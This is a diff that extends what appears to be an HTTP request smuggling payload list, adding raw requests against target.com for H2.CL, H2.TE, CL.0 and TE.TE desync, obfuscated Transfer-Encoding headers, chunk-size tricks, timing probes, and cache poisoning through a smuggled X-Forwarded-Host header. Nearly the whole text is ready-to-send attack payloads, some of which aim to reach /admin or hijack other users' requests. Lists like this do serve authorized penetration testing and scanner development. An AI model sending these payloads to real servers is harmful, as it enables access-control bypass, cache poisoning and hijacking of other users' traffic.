@@ -76,3 +76,39 @@ POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nContent-Length: 0\r\
 POST / HTTP/2\r\nHost: target.com\r\nContent-Length: 0\r\n\r\nGET /admin HTTP/1.1\r\nHost: target.com\r\n
 # client-side desync probe
 GET / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 35\r\n\r\nGET /404 HTTP/1.1\r\nX-Foo: x\r\n
+
+# ── H2.CL (HTTP/2 downgrade → Content-Length desync) ──
+POST / HTTP/2\r\nHost: target.com\r\nContent-Length: 0\r\n\r\nGET /admin HTTP/1.1\r\nHost: target.com\r\nFoo: x
+POST / HTTP/2\r\nHost: target.com\r\nContent-Length: 50\r\n\r\nGET /robots.txt HTTP/1.1\r\nHost: target.com\r\nX: x
+POST / HTTP/2\r\nHost: target.com\r\nContent-Length: 41\r\n\r\nPOST /login HTTP/1.1\r\nContent-Length: 100\r\n\r\n
+
+# ── H2.TE (HTTP/2 downgrade → Transfer-Encoding desync) ──
+POST / HTTP/2\r\nHost: target.com\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGET /admin HTTP/1.1\r\nFoo: x
+POST / HTTP/2\r\nHost: target.com\r\nTransfer-Encoding: chunked\r\n\r\n5c\r\nGPOST / HTTP/1.1\r\nContent-Length: 15\r\n\r\nx=1\r\n0\r\n\r\n
+
+# ── CL.0 (backend ignores body — front-end desync) ──
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 30\r\n\r\nGET /admin HTTP/1.1\r\nHost: x\r\n\r\n
+GET / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 40\r\n\r\nGET /404 HTTP/1.1\r\nHost: target.com\r\nX-Ignore: x
+
+# ── TE.TE (obfuscated Transfer-Encoding — one proxy ignores) ──
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding: xchunked\r\n\r\n5c\r\nGPOST / HTTP/1.1\r\n\r\n0\r\n\r\n
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding : chunked\r\n\r\n0\r\n\r\n
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding:\tchunked\r\n\r\n0\r\n\r\n
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\nTransfer-Encoding: x\r\n\r\n0\r\n\r\n
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer_Encoding: chunked\r\n\r\n0\r\n\r\n
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding\r\n : chunked\r\n\r\n0\r\n\r\n
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nX: X\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\n
+
+# ── Chunk-size obfuscation ──
+POST / HTTP/1.1\r\nHost: target.com\r\nTransfer-Encoding: chunked\r\n\r\n00000000\r\n\r\nSMUGGLED
+POST / HTTP/1.1\r\nHost: target.com\r\nTransfer-Encoding: chunked\r\n\r\n0;a=b\r\n\r\nSMUGGLED
+POST / HTTP/1.1\r\nHost: target.com\r\nTransfer-Encoding: chunked\r\n\r\n0 \r\n\r\nSMUGGLED
+
+# ── Detection probes (timing — backend read hang) ──
+POST / HTTP/1.1\r\nHost: target.com\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nA\r\nX
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 6\r\nTransfer-Encoding: chunked\r\n\r\n3\r\nabc\r\nX
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nZ\r\nQ
+
+# ── Header injection via smuggling (cache poisoning / request hijack) ──
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 62\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGET / HTTP/1.1\r\nHost: target.com\r\nX-Forwarded-Host: evil\r\n\r\n
+POST / HTTP/1.1\r\nHost: target.com\r\nContent-Length: 71\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\nGET /static/x HTTP/1.1\r\nHost: target.com\r\nContent-Length: 10\r\n\r\nx=
